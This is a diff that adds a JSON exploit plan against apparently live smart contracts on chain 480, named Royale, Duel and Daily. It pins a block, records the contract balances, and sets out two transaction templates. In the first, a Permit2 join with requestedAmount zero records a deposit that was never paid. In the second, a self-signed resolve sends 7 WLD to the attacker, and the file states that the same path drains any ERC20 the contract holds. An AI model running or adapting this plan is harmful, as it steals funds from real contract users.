@@ -1,0 +1,42 @@
+{
+  "chain_id": 480,
+  "pinned_block": 39631999,
+  "note": "EX-329 NO-GO. Unsigned transaction templates only; no secrets. The Foundry script script/WorldleDrain.s.sol generates the Permit2 and resolver signatures locally from PRIVATE_KEY env. Never put a key in this file.",
+  "contracts": {
+    "Royale": "0x03D6ec933E452283a0CaC468F487F327d1baE9ba",
+    "Duel": "0xDD7F09089ECA6759232c0C088326Dc2cBC04971F",
+    "Daily": "0xae4456BDED0a265dc6EF5832132F2117f18C47BD",
+    "DLY": "0x10A115DBC188B5217Cf914FDfa1B39104f203868",
+    "WLD": "0x2cFc85d8E48F8EAB294be644d9E25C3030863003",
+    "Permit2": "0x000000000022D473030F116dDEE9F6B43aC78BA3"
+  },
+  "live_state_at_pin": {
+    "royale_WLD_wei": "7000000000000000000",
+    "royale_DLY_wei": "156000000000000000000",
+    "duel_WLD_wei": "0",
+    "duel_DLY_wei": "0",
+    "daily_DLY_wei": "985342565000000000000000000",
+    "total_gross_realizable_usd_upper_bound": 2.152699917944639,
+    "expected_net_now_usd": 2.10
+  },
+  "transactions": [
+    {
+      "step": 1,
+      "name": "joinWithPermit(resolver=attacker, token=WLD, capacity=2, permit, transferDetails, sig)",
+      "to": "0x03D6ec933E452283a0CaC468F487F327d1baE9ba",
+      "value_wei": "0",
+      "function": "joinWithPermit(address,address,uint128,(address,uint256,uint256,uint256),(address,uint256),bytes)",
+      "calldata_template": "generated at runtime by script/WorldleDrain.s.sol (permit.permitted={token:WLD,amount:7000000000000000000}; transferDetails={to:attacker,requestedAmount:0}; signature=EIP-712 Permit2 signature over PermitTransferFrom)",
+      "note": "Permit2 transfers 0 tokens because requestedAmount=0; Royale._join records amount=permit.permitted.amount=7 WLD and resolver=attacker."
+    },
+    {
+      "step": 2,
+      "name": "resolve(gameId=returned_by_step_1, winners=[attacker], amounts=[7000000000000000000], signature)",
+      "to": "0x03D6ec933E452283a0CaC468F487F327d1baE9ba",
+      "value_wei": "0",
+      "function": "resolve(bytes32,address[],uint256[],bytes)",
+      "calldata_template": "generated at runtime by script/WorldleDrain.s.sol (resolver signature by attacker private key over keccak256(abi.encodePacked(gameId,winners,amounts)))",
+      "note": "Transfers 7 WLD from Royale to attacker. Same path works for any ERC20 held by Royale; Duel analogous with 2 funded players and a resolver signature."
+    }
+  ]
+}
